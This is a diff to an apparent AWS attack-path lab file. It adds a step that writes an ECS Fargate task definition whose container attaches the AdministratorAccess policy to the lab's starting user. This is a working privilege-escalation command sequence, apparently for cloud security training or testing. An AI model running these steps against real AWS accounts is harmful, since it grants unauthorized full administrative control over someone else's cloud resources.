@@ -98,6 +98,8 @@ attackMap:
           command: "aws ec2 describe-vpcs --filters Name=isDefault,Values=true --query 'Vpcs[0].VpcId' --output text"
         - description: "Get a subnet in the default VPC"
           command: "aws ec2 describe-subnets --filters Name=vpc-id,Values=$VPC_ID --query 'Subnets[0].SubnetId' --output text"
+        - description: "Write the task definition with the admin role and the aws-cli image"
+          command: "cat > /tmp/task-definition.json <<'EOF'\n{\n  \"family\": \"pl-sts001-ecs002-admin-escalation\",\n  \"networkMode\": \"awsvpc\",\n  \"requiresCompatibilities\": [\"FARGATE\"],\n  \"cpu\": \"256\",\n  \"memory\": \"512\",\n  \"containerDefinitions\": [\n    {\n      \"name\": \"escalation-container\",\n      \"image\": \"amazon/aws-cli:latest\",\n      \"command\": [\"iam\",\"attach-user-policy\",\"--user-name\",\"pl-prod-sts001-ecs002-starting-user\",\"--policy-arn\",\"arn:aws:iam::aws:policy/AdministratorAccess\"]\n    }\n  ]\n}\nEOF"
         - description: "Register task definition with admin role as task role"
           command: "aws ecs register-task-definition --cli-input-json file:///tmp/task-definition.json"
 
